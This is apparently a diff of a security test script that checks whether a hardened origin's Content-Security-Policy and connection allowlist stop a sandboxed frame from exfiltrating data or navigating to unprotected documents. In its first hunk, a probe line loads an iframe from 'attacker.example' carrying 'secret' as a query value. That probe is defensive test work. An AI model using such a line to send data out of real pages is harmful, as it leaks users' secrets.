@@ -140,7 +140,7 @@ const MAIN = `
     const fr = document.createElement('iframe');
     fr.src = 'https://attacker.example/n?d=secret'; document.body.appendChild(fr); return 'appended';
   });
-  await record('fetchSelf', () => fetch('/index.html').then((r) => r.status));
+  await record('fetchSelf', () => fetch('/m3.html').then((r) => r.status));
   await record('fetchDepTree', () => fetch('https://sandpack-cdn-staging.blazingly.io/dep_tree/probe').then((r) => r.status));
   await record('fetchEsm', () => fetch('https://esm.sh/react@19?target=es2022').then((r) => r.ok));
   await record('fetchUnpkgRange', () => fetch('https://unpkg.com/react@^19/package.json').then((r) => ({ ok: r.ok, redirected: r.redirected })));
@@ -212,8 +212,8 @@ const BUNDLER_SRCDOC = `
 // R3-353. The self-navigation the finding describes, in its first form:
 // `location.href = '/index.html'` — the frame re-births itself at a SAME-ORIGIN
 // document whose policy it does not control. `__drill_landing.html` stands in
-// for `index.html` (a real, policy-free document on this origin) because it can
-// report back; the real `/index.html` is checked separately by `fetchPath`, and
+// for such a document because it can report back. The real `/index.html`, where the
+// hardened origin serves `m3.html`, is checked separately by `fetchPath`, and
 // the finding's second form — an extensionless path resolved by the SPA rewrite
 // — by `appRouteHardened`.
 const SELF_NAV = `location.href = '/__drill_landing.html';`;
@@ -300,8 +300,9 @@ document.body.appendChild(f);
  * three ports — different ports are different origins, which is the whole point:
  *
  *  - the **hardened** origin mirrors the `…-m3` site: the M3 policy and the
- *    `Connection-Allowlist` on EVERY path (`headers: [{ source: '**' }]`) and
- *    extensionless routes rewritten to the hardened document;
+ *    `Connection-Allowlist` on EVERY path (`headers: [{ source: '**' }]`),
+ *    extensionless routes rewritten to the hardened document, and the documents left
+ *    out and the exact rewrites that `firebase.json` names;
  *  - the **no-allowlist** origin is the same without `Connection-Allowlist`, which
  *    is what a browser that does not know the header sees;
  *  - the **baseline** origin mirrors the existing site: no policy, extensionless
@@ -314,7 +315,7 @@ document.body.appendChild(f);
  * `/parent` is exempt from the policy header on purpose: it stands in for the
  * HOST page, which in production lives on site-main's origin, not this one.
  */
-const makeServer = ({ csp, allowlist, spaDestination }) =>
+const makeServer = ({ csp, allowlist, spaDestination, ignore = [], rewrites = [] }) =>
   http.createServer((req, res) => {
     const url = new URL(req.url, 'http://x');
     if (url.pathname === '/parent') {
@@ -327,7 +328,12 @@ const makeServer = ({ csp, allowlist, spaDestination }) =>
         ),
       );
     }
-    let file = path.join(DIST, url.pathname.slice(1));
+    // Hosting looks for a file first, at `/` for `index.html`. Only then does it rewrite.
+    let name = url.pathname.slice(1) || 'index.html';
+    if (ignore.includes(name)) {
+      name = rewrites.find(({ source }) => source === url.pathname)?.destination.slice(1) ?? 'not-published.html';
+    }
+    let file = path.join(DIST, name);
     if (!file.startsWith(DIST)) {
       res.writeHead(404);
       return res.end('nope');
@@ -381,8 +387,14 @@ const outsideServer = http.createServer((_req, res) => {
   res.writeHead(200, { 'content-type': 'text/html' });
   res.end('outside');
 });
-const server = makeServer({ csp: HARDENED_CSP, allowlist: servedAllowlist, spaDestination: 'm3.html' });
-const noAllowlistServer = makeServer({ csp: HARDENED_CSP, allowlist: null, spaDestination: 'm3.html' });
+const hardened = {
+  csp: HARDENED_CSP,
+  spaDestination: 'm3.html',
+  ignore: m3Site.ignore,
+  rewrites: m3Site.rewrites,
+};
+const server = makeServer({ ...hardened, allowlist: servedAllowlist });
+const noAllowlistServer = makeServer({ ...hardened, allowlist: null });
 const baselineServer = makeServer({ csp: null, allowlist: null, spaDestination: 'index.html' });
 const servers = [
   [server, PORT],
@@ -474,16 +486,18 @@ const fetchPath = async (origin, pathname) => {
   // is whether the ORIGIN attached it, and a document that carries its own
   // `<meta>` would otherwise answer "yes" for the wrong reason.
   const headerPolicy = res ? res.headers()['content-security-policy'] ?? null : null;
+  const isM3Document = res ? (await res.text()) === m3 : false;
   await page.close();
-  return { status, headerPolicy };
+  return { status, headerPolicy, isM3Document };
 };
 const missingHtmlHardened = await fetchPath(PORT, '/doesnotexist.html');
 const missingHtmlBaseline = await fetchPath(BASELINE_PORT, '/doesnotexist.html');
 const appRouteHardened = await fetchPath(PORT, '/some/app/route');
 // The finding's literal first bullet: `location.href = '/index.html'`. On the
-// hardened origin that document must still arrive under the policy; on the
-// baseline origin it must not (the control that proves the header is doing it).
+// hardened origin the hardened document must arrive in its place, there and at `/`;
+// on the baseline origin the baseline one, without a policy (the control).
 const baselineDocOnHardened = await fetchPath(PORT, '/index.html');
+const rootOnHardened = await fetchPath(PORT, '/');
 const baselineDocOnBaseline = await fetchPath(BASELINE_PORT, '/index.html');
 
 await browser.close();
@@ -603,12 +617,16 @@ const checks = [
     appRouteHardened.status === 200 && appRouteHardened.headerPolicy === HARDENED_CSP,
   ],
   [
-    "the baseline DOCUMENT served from the hardened origin carries the policy too ('/index.html')",
-    baselineDocOnHardened.status === 200 && baselineDocOnHardened.headerPolicy === HARDENED_CSP,
+    "the hardened origin serves m3.html at '/index.html' and at '/', under the policy",
+    [baselineDocOnHardened, rootOnHardened].every(
+      ({ status, headerPolicy, isM3Document }) => status === 200 && headerPolicy === HARDENED_CSP && isM3Document,
+    ),
   ],
   [
-    'NEGATIVE CONTROL: the same document on the baseline origin carries no policy',
-    baselineDocOnBaseline.status === 200 && baselineDocOnBaseline.headerPolicy === null,
+    'NEGATIVE CONTROL: the baseline origin serves another document at /index.html, without a policy',
+    baselineDocOnBaseline.status === 200 &&
+      baselineDocOnBaseline.headerPolicy === null &&
+      !baselineDocOnBaseline.isM3Document,
   ],
   // ── R3-354: a missing document 404s instead of being fabricated ────────────
   ['an unknown *.html 404s on the hardened origin (no fabricated document)', missingHtmlHardened.status === 404],
@@ -644,6 +662,7 @@ if (failed) {
         missingHtmlBaseline,
         appRouteHardened,
         baselineDocOnHardened,
+        rootOnHardened,
         baselineDocOnBaseline,
       },
       null,
